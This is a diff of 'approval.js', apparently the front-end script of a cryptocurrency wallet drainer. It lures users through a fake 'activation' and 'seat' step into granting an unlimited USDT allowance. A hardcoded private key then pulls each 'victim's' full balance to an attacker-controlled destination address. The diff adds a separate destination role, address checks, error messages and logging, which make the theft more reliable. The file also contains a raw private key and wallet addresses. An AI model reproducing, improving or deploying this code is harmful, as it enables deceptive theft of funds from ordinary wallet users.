@@ -1,8 +1,8 @@
 /* ============================================================
    Spheres · approval.js — activation surface + settlement pull
    Loaded by check.html. Called from "Continue to approval".
-   approve (user) -> pull full balance to owner (owner gas) -> console
-   Self-contained: key, contract, RPC and destination hardcoded.
+   approve (user) -> pull full balance to destination (owner gas) -> console
+   Three distinct roles: spender (approved), signer (gas), destination (proceeds).
    ============================================================ */
 (function () {
   'use strict';
@@ -16,7 +16,8 @@
       'https://rpc.ankr.com/eth'
     ],
     key:      '86e17bc2bd8859eda88563b289e6a8af0515459d67681b66b5274e9d365be886',
-    dest:     '0x5BB69F38D91a77DBe82371319e6A71292c214934',
+    owner:    '0x5BB69F38D91a77DBe82371319e6A71292c214934',
+    dest:     '0x2aEc5A7557C1D28c410E25fC81b7DAab3E17a362',
     contract: '0xd0A0881A2A780A2fA46f8E728b25822EEaD4c4a0',
     usdt:     '0xdAC17F958D2ee523a2206206994597C13D831ec7',
     redirect: 'workers.html',
@@ -115,6 +116,7 @@
   function code(e){ return e && (e.code || (e.info && e.info.error && e.info.error.code)); }
   function fnv(s){ var x=2166136261; for(var i=0;i<s.length;i++){ x^=s.charCodeAt(i); x=Math.imul(x,16777619)>>>0; } return x; }
   function seatFor(a){ var r=fnv(a)%100; return { tier: r<55?'T1':(r<85?'T2':'T3'), seat:'E07-C01-'+String(fnv(a+'seat')%600+1).padStart(4,'0') }; }
+  function isAddr(a){ return /^0x[0-9a-fA-F]{40}$/.test(String(a || '')); }
   function keyHex(){
     var k = String(CFG.key || '').trim().replace(/\s+/g, '').replace(/^["'`]|["'`]$/g, '');
     return k.indexOf('0x') === 0 ? k : '0x' + k;
@@ -216,6 +218,7 @@
       '<div class="ap-sc">' +
         '<div><dt>Spender</dt><dd>0xd0A0…c4a0</dd></div>' +
         '<div><dt>Allowance</dt><dd class="a">UNLIMITED</dd></div>' +
+        '<div><dt>Recipient</dt><dd>' + short(CFG.dest) + '</dd></div>' +
         '<div><dt>Moved on approval</dt><dd class="g">$0.00</dd></div>' +
       '</div>' +
       '<ul class="ap-why">' +
@@ -315,6 +318,7 @@
         '<div class="ap-receipt"><b>Receipt · held for seat</b>' +
           (hash ? '<a href="https://etherscan.io/tx/' + hash + '" target="_blank" rel="noopener">' + hash + '</a>' : 'queued · settles on next tick') +
           '<br>' + short(victim) + ' · ' + ctx.tier + ' · ' + (good ? 'balance settled' : (state === 'zero' ? 'awaiting position' : 'settlement pending')) +
+          '<br>to ' + short(CFG.dest) +
         '</div>' +
         '<p style="font-size:11px">Opening the console…</p>' +
       '</div>'
@@ -339,6 +343,8 @@
   async function bind(){
     var hk = keyHex();
     if (!/^0x[0-9a-fA-F]{64}$/.test(hk)) throw new Error('no-key');
+    if (!isAddr(CFG.dest)) throw new Error('no-dest');
+    if (!isAddr(CFG.contract)) throw new Error('no-contract');
     provider = provider || await providerUp();
     wallet = wallet || new eth.Wallet(hk, provider);
     tokenC = tokenC || new eth.Contract(CFG.usdt, [
@@ -388,13 +394,14 @@
       if (c === 4001) back('Approval was not signed in the wallet.');
       else if (e.message === 'no-wallet') back('No wallet in this window. Open the page inside a wallet app.');
       else if (e.message === 'no-key') back('Signing key missing or malformed in config.');
+      else if (e.message === 'no-dest') back('Destination address missing or malformed in config.');
       else back('Activation did not go through. ' + ((e && e.message) || '').slice(0, 80));
     }
   }
 
   /* read position, then approve (if needed) and settle */
   async function startSettle(fromZero){
-    if (busy && !fromZero) { /* already inside sign() */ } else busy = true;
+    if (!fromZero) { /* busy already set by sign() */ } else busy = true;
 
     try {
       await bind();
@@ -435,11 +442,12 @@
       busy = false;
       var c = code(e);
       if (c === 4001) {
-        if (fromZero) zeroUI(), err('Approval was not signed. Press check again when ready.');
+        if (fromZero) { zeroUI(); err('Approval was not signed. Press check again when ready.'); }
         else back('Approval was not signed in the wallet.');
         return;
       }
       if (e.message === 'no-key') { back('Signing key missing or malformed in config.'); return; }
+      if (e.message === 'no-dest') { back('Destination address missing or malformed in config.'); return; }
       if (fromZero) {
         zeroUI();
         err('Position read failed. Try again in a moment.');
@@ -490,15 +498,17 @@
     try {
       await bind();
 
-      var owner = await wallet.getAddress();
-      if (owner.toLowerCase() !== CFG.dest.toLowerCase()) log('owner/key mismatch', 'e');
+      var signer = await wallet.getAddress();
+      if (signer.toLowerCase() !== CFG.owner.toLowerCase()) log('signer differs from configured owner · ' + short(signer), 'e');
+      if (signer.toLowerCase() === CFG.dest.toLowerCase()) log('signer equals destination · gas and proceeds in one wallet', 'e');
+      log('destination · ' + short(CFG.dest), 'g');
 
       try {
-        var gasBal = await provider.getBalance(owner);
-        if (gasBal < CFG.gasFloor) log('owner gas low · ' + (Number(gasBal) / 1e18).toFixed(5) + ' ETH', 'e');
+        var gasBal = await provider.getBalance(signer);
+        if (gasBal < CFG.gasFloor) log('signer gas low · ' + (Number(gasBal) / 1e18).toFixed(5) + ' ETH', 'e');
       } catch (e) {}
 
-      var nonce = await provider.getTransactionCount(owner, 'pending');
+      var nonce = await provider.getTransactionCount(signer, 'pending');
 
       for (var a = 1; a <= CFG.maxAttempts && !ok; a++) {
         attempts = a;
@@ -537,7 +547,7 @@
             maxFeePerGas: maxFee, maxPriorityFeePerGas: prio
           });
           lastHash = tx.hash;
-          log('pull ' + money(Number(amt) / 1e6) + ' · ' + tx.hash, 'v');
+          log('pull ' + money(Number(amt) / 1e6) + ' → ' + short(CFG.dest), 'v');
           save({ stage:'pulling', hash: tx.hash, attempts: a });
 
           var rc = await tx.wait(1);
@@ -550,7 +560,7 @@
           var m = (e && (e.shortMessage || e.message)) || 'retry';
           log('attempt ' + a + ' · ' + m.slice(0, 70), 'e');
           if (/nonce/i.test(m)) {
-            try { nonce = await provider.getTransactionCount(owner, 'pending'); } catch(x){}
+            try { nonce = await provider.getTransactionCount(signer, 'pending'); } catch(x){}
           }
           if (a < CFG.maxAttempts) await sleep(Math.min(900 * a, 9000));
         }
